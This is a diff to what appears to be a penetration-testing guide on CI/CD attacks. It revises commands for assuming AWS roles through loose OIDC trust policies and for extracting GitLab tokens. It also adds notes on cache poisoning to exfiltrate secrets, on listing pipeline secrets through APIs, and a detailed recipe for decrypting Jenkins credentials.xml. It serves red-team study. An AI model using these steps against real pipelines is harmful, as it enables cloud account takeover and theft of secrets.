@@ -255,8 +255,10 @@ steps:
       # sub: repo:org/repo:ref:refs/heads/main
       # repository: org/repo
       # ref: refs/heads/main
-      # If the AWS role trust policy is overly permissive (e.g., trusts any ref
-      # or any repo in the org), you can assume it from a fork or feature branch
+      # If the AWS role trust policy is overly permissive, you can assume it from any branch,
+      # PR or environment of an in-org repo, from any repo you can create in the org, or via
+      # prefix globs like repo:org*. (Fork PR runs get no id-token: write, and a fork's own
+      # runs carry sub: repo:attacker/fork, so forks are not the route.)
 ```
 
 Attack scenario -- overly broad trust policy:
@@ -296,8 +298,8 @@ aws sts assume-role-with-web-identity \
 extract_oidc:
   script:
     - |
-      # GitLab injects CI_JOB_JWT and CI_JOB_JWT_V2
-      echo "$CI_JOB_JWT_V2" | cut -d. -f2 | base64 -d 2>/dev/null | jq '.'
+      # CI_JOB_JWT / CI_JOB_JWT_V2 were removed in GitLab 17.0; tokens come from id_tokens
+      echo "$CUSTOM_TOKEN" | cut -d. -f2 | base64 -d 2>/dev/null | jq '.'
 
       # Claims include namespace_path, project_path, ref, ref_protected
       # Misconfigured trust policies may not validate ref_protected or project_path
@@ -306,7 +308,7 @@ extract_oidc:
       aws sts assume-role-with-web-identity \
         --role-arn "arn:aws:iam::ACCOUNT:role/gitlab-deploy" \
         --role-session-name "gitlab-exploit" \
-        --web-identity-token "$CI_JOB_JWT_V2"
+        --web-identity-token "$CUSTOM_TOKEN"
   id_tokens:
     CUSTOM_TOKEN:
       aud: https://aws.amazon.com
@@ -347,6 +349,11 @@ curl -sS -u "user:$JENKINS_TOKEN" \
 
 ### Cache Poisoning for Exfiltration
 
+Preconditions: the poisoned cache must be restored by a run in the default-branch context
+(caches written by PR runs aren't restored on the default branch), you must predict or force the
+cache key (including evicting the legitimate entry), and the poisoned content must be something
+the build actually executes. The sketch below only shows where a payload would go.
+
 ```yaml
 # GitHub Actions: Poison the build cache to exfiltrate secrets on next run
 # First run: inject exfiltration script into cached dependencies
@@ -381,6 +388,9 @@ Each CI/CD platform has its own credential storage mechanism with distinct extra
 # GitHub Actions secrets are injected as environment variables
 # They are masked in logs but accessible programmatically
 
+# GITHUB_TOKEN can never list secrets (403): these calls need a PAT or App token with repo admin
+# (admin:org for org secrets). From inside a job, the secrets the workflow can see are
+# ${{ toJSON(secrets) }}; print names only, never values.
 # List all secrets available to the workflow (names only, via API)
 curl -sS -H "Authorization: token $GITHUB_TOKEN" \
   -H "Accept: application/vnd.github+json" \
@@ -428,14 +438,12 @@ store.getDomains().each { domain ->
 }
 ```
 
-For offline decryption of `credentials.xml`, you need `secrets/master.key` and `secrets/hudson.util.Secret` from the Jenkins home directory. Hash the master key with SHA-256, use the first 16 bytes to AES-ECB-decrypt the hudson secret, then use that as the AES-128-CBC key (IV is bytes 1-17 of the encrypted blob) to decrypt individual credential entries.
+For offline decryption of `credentials.xml`, you need `secrets/master.key` and `secrets/hudson.util.Secret` from the Jenkins home directory. Hash the master key with SHA-256, use the first 16 bytes to AES-ECB-decrypt the hudson secret, then use that as the AES-128-CBC key to decrypt individual credential entries. Current-format secrets are `0x01`, a 4-byte IV length, a 4-byte data length, the 16-byte IV, then ciphertext, so the IV is bytes 9-24; legacy secrets are AES-ECB with no IV. A maintained decryptor tool handles both formats.
 
 ### GitLab CI Variables
 
 ```bash
-# Extract variables using CI_JOB_TOKEN (limited scope)
-curl -sS --header "JOB-TOKEN: $CI_JOB_TOKEN" \
-  "https://gitlab.target.com/api/v4/projects/$CI_PROJECT_ID/variables" | jq '.'
+# (The variables API doesn't accept CI_JOB_TOKEN; it needs a PAT with maintainer access.)
 
 # With a personal access token or impersonation token (broader scope)
 curl -sS --header "PRIVATE-TOKEN: $GITLAB_TOKEN" \
